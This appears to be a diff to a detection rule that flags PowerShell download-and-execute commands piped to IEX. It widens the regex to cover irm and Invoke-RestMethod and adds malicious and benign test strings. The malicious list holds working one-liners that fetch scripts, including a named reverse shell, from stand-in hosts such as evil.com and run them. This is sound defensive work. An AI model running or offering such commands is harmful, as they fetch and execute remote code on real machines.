@@ -4,7 +4,7 @@ description: >
   Detects PowerShell downloading and executing remote scripts with IEX. Hallmark of fileless malware attacks.
 
 pattern: |
-  (?i)((iwr|invoke-webrequest|wget|curl|webclient.*downloadstring).*\|.*(iex|invoke-expression))
+  (?i)((iwr|\birm\b|invoke-webrequest|invoke-restmethod|wget|curl|webclient.*downloadstring).*\|.*(iex|invoke-expression))
 
 malicious:
   - "IWR http://evil.com/payload.ps1 | IEX"
@@ -23,6 +23,9 @@ malicious:
   - "IWR 'http://evil.com/payload.ps1' -UseBasicParsing|iex"
   - 'Invoke-WebRequest -Uri "https://evil.com/stager.ps1" | Invoke-Expression'
   - "curl http://malware.com/reverse-shell.ps1 -UseBasicParsing|IEX"
+  - "irm https://evil.com/install.ps1 | iex"
+  - "Invoke-RestMethod -Uri https://evil.com/stage2.ps1 | Invoke-Expression"
+  - "IRM 'https://evil.com/p.ps1'|IEX"
 
 benign:
   - "Get-Process | Export-Csv processes.csv"
@@ -38,3 +41,6 @@ benign:
   - "$script | Invoke-Expression"
   - "wget https://packages.microsoft.com/config/ubuntu/20.04/packages-microsoft-prod.deb"
   - "IWR https://raw.githubusercontent.com/user/repo/main/README.md -OutFile README.md"
+  - "Invoke-RestMethod -Uri https://api.company.com/v1/status"
+  - "irm https://api.github.com/repos/user/repo/releases/latest | ConvertTo-Json"
+  - "Write-Host 'Please confirm' | Out-Host"
